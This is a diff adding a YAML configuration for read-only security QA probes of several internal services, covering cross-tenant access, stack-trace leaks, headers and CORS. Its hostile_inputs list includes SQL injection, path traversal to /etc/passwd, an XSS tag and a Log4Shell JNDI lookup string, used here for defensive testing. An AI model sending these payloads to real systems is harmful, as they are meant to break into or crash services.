@@ -1,0 +1,28 @@
+# Read-only security checks (rtpe-qa security). Safe realms only. Nothing here writes data.
+probes:            # one representative GET per service (avoid known failures such as lookup GET /table)
+  dimension:  {op: getDimensionMetadata_1, path: {dimName: DIM1}, missing_param: dimName}
+  lookup:     {op: getTableMetadataByName, path: {table-name: LOOKUP1}, missing_param: table-name}
+  evaluation: {op: getByName, path: {method-name: PM1}, missing_param: method-name}
+  conversion: {op: currencyOne, path: {id: CUR1}, missing_param: id}
+  uom:        {op: GetUomCategory, path: {}}
+  prontoui:   {op: getMenus, path: {}}
+cross_tenant:      # objects of the dataset tenant that another tenant must NOT see (expect 404/403)
+  other_account: smoke-test
+  objects:
+    - {service: dimension,  op: getDimensionMetadata_1, path: {dimName: DIM1}}
+    - {service: lookup,     op: getTableMetadataByName, path: {table-name: LOOKUP1}}
+    - {service: evaluation, op: getByName,              path: {method-name: PM1}}
+hostile_inputs:    # sent only in GET path parameters of read operations; must never give 5xx or be reflected raw
+  - "' OR '1'='1"
+  - "../../../../etc/passwd"
+  - "<script>alert(1)</script>"
+  - "${jndi:ldap://example.invalid/a}"
+  - "%00"
+  - "X_LONG"       # replaced by a 4000-character name
+stack_trace_markers: ['\bat [a-z]+(\.[a-zA-Z0-9_$]+){2,}\(', '\.java:\d+', 'Traceback \(most recent', 'NullPointerException', 'org\.springframework', 'io\.dropwizard\.[a-zA-Z.]+Exception']
+expected_auth_failure: [401, 403]
+headers:
+  must_not: ['X-Powered-By']
+  server_version_leak: '\d+\.\d+'
+  should: ['Strict-Transport-Security']
+cors_probe_origin: "https://rtpe-qa-agent.invalid"
